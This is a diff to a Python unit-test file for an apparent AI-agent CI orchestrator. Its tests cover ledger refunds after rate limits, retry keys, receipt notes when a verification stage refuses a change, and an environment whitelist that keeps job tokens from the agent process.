+            self.finish()
+        self.assertEqual((len(self.gh.did("create_pull")), self.control.did("dispatch")), (1, []))
+        with mock.patch.dict(os.environ, {"RUNNER_TEMP": self.tmp.name}):
+            self.assertEqual(work.ledgerwrite.lost(), ["accounts"], "and the run still fails for its limit, in the job after")
+
+    def test_a_start_is_never_taken_back_a_second_time_when_the_first_line_may_be_there(self):
+        """The planner counts refunds against starts: two of one run take back an earlier start too."""
+        real, wait = work.ledgerwrite._append, {"AGENT_RESULT": "skipped", "VERIFY_RESULT": "skipped", "REVIEW_RESULT": "skipped", "VERIFY_STATE": "", "REVIEW_STATE": ""}
+        restart = ("the account broker restarted", fx.NOW, "")
+        for env, lost in (({"REVIEW_STATE": "unavailable"}, restart), ({"PREPARE_STATUS": "prior_gone", **wait}, ("", None, "")),
+                          ({"PREPARE_STATUS": "ledgers_stale", **wait}, ("", None, ""))):
+            for maybe, where in ((True, "store"), (False, "store"), (True, "github"), (False, "github")):
+                asked = []
+
+                def append(gh, cfg, base, line, *more, **kw):
+                    if "kind=refund" in line:
+                        asked.append(line)
+                        if len(asked) == 1:
+                            raise work.ledgerwrite.NotWritten("no answer", maybe=maybe) if where == "store" else GitHubError(502 if maybe else 422, "POST", "x", "no answer")
+                    return real(gh, cfg, base, line, *more, **kw)
+                self.handoff(bundle="REVIEW_STATE" in env and env["REVIEW_STATE"] == "unavailable")
+                with mock.patch.object(work.ledgerwrite, "_append", append), mock.patch.object(work, "broker_restart_during", return_value=lost):
+                    self.finish(**env)
+                if maybe:
+                    self.assertEqual(len(asked), 1, env)
+                else:
+                    self.assertGreaterEqual(len(asked), 2 if lost[0] else 1, env)
+
+    def test_github_s_limit_after_a_start_was_taken_back_takes_back_no_other(self):
+        """`finish` stopped by the limit once its refund was written, or may be: main's handler writes none beside it."""
+        for error, more in ((None, 0), (work.ledgerwrite.NotWritten("no answer", maybe=True), 0), (GitHubError(0, "POST", "x", "network error"), 0),
+                            (GitHubError(403, "POST", "x", "refused"), 1)):
+            work.TAKEN_BACK[0] = False
+            with mock.patch.object(work.ledgerwrite, "append", side_effect=[error] if error else None), contextlib.suppress(GitHubError):
+                work.take_back(None, None, "a refund")
+            with mock.patch.object(work.ledgerwrite, "append") as append, mock.patch.object(work, "setup", return_value=(None, {"repo": "app", "issue": 7, "epoch": "20261222T120000Z"})), \
+                    mock.patch.object(work.runtime, "github_from_env", return_value=mock.Mock(exhausted=None)), mock.patch.object(work, "keep_approved") as kept, \
+                    mock.patch.object(work.runtime, "run_id", return_value=11):
+                work.refund_for_limit(work.RateLimited(403, "POST", "x", "limit", 0))
+            self.assertEqual((append.call_count, kept.call_count), (more, 1), error)
+        self.finish(REVIEW_STATE="approved")
+        self.assertEqual(work.TAKEN_BACK, [False], "each run its own")
+
+    def test_a_second_attempt_of_the_last_job_takes_the_start_back_under_the_same_key(self):
+        """A job run again is a new process: in the store its refund is the first one again (`once`), and counts once."""
+        keys = []
+        for run in (11, 11, 12):
+            work.TAKEN_BACK[0] = False
+            with mock.patch.object(work.ledgerwrite, "append", side_effect=lambda *_a, once, **_k: keys.append(once)), mock.patch.object(work.runtime, "run_id", return_value=run):
+                work.take_back(None, None, "a refund")
+        work.TAKEN_BACK[0] = False
+        self.assertEqual((keys[0] == keys[1], keys[1] == keys[2]), (True, False))
+
+    def test_on_the_lab_s_forge_a_second_try_takes_the_start_back_once(self):
+        """There each try is a run of its own, so the key is the chain's start, and the store refuses the other words of the second."""
+        keys, before = [], work.ledgerwrite.NotWritten("differs", before=True)
+        with mock.patch.dict(os.environ, {"AGENT_RUN_PLACE": "forge", "RUN_START": "a" * 32}):
+            for run, answer in ((11, None), (12, before)):
+                work.TAKEN_BACK[0] = False
+                with mock.patch.object(work.ledgerwrite, "append", side_effect=[answer] if answer else None) as append, mock.patch.object(work.runtime, "run_id", return_value=run):
+                    work.take_back(None, None, "a refund")
+                keys.append(append.call_args.kwargs["once"])
+                self.assertEqual(work.TAKEN_BACK, [True], "and the caller hears that it is taken back")
+        work.TAKEN_BACK[0] = False
+        self.assertEqual(keys, ["refund of start " + "a" * 32] * 2)
 
     def test_an_account_benched_for_everyone_is_not_picked(self):
         self.control.state_issue("Accounts", 1, [fx.limit(2, "schedule morning")])
@@ -3653,7 +5373,9 @@ class Stages(WorkBase):
         self.finish(VERIFY_STATE="refused", VERIFY_REASON="the change touches a test file the task did not open", REVIEW_RESULT="skipped", REVIEW_STATE="")
         ((_, note),) = self.notes()
         self.assertEqual(note["source"], "receipt")
-        self.assertIn("not published; they are not kept", note["work"])
+        self.assertEqual(note["work"], "made but not pushed (stand-in: the push was refused)")
+        self.assertEqual(note["stop"], "checks")
+        self.assertEqual(note["next"], work.stoppedwork.next_words("checks"))
         self.assertIn("a test file the task did not open", note["ended"])
         self.assertEqual(note["ghost"]["decisions"], [{"what": "Whitespace counts as empty", "why": "same crash"}])
 
@@ -3802,10 +5524,10 @@ class RunPrint(unittest.TestCase):
 
     def test_the_environment_is_a_whitelist(self):
         result, seen = self.run_print(self.OK, extra_env={"GH_TOKEN": "read-only"})
-        self.assertEqual(result, {"ok": True, "text": "the answer", "turns": 3, "subtype": "success", "limited": False, "error": "", "stop_reason": "", "sources": [], "usage": None, "usage_windows": [], "resets_at": None,
+        self.assertEqual(result, {"ok": True, "text": "the answer", "turns": 3, "subtype": "success", "limited": False, "error": "", "stop_reason": "", "sources": [], "not_fetched": [], "usage": None, "usage_windows": [], "resets_at": None,
                                   "usage_before": [], "tokens": None, "session_id": ""})
         env = seen["options"]["env"]
-        self.assertEqual(sorted(env), ["CLAUDE_CODE_DISABLE_NONESSENTIAL_TRAFFIC", "CLAUDE_CODE_OAUTH_TOKEN", "DISABLE_AUTOUPDATER", "GH_TOKEN", "HOME", "LANG", "PATH"])
+        self.assertEqual(sorted(env), ["CLAUDE_CODE_DISABLE_NONESSENTIAL_TRAFFIC", "CLAUDE_CODE_OAUTH_TOKEN", "DISABLE_AUTOUPDATER", "FLUTTER_SUPPRESS_ANALYTICS", "GH_TOKEN", "HOME", "LANG", "PATH"])
         self.assertNotIn("must-not-leak", repr(env))
         self.assertNotIn("job-token", repr(env))
         self.assertEqual(seen["options"]["input"], b"the prompt")
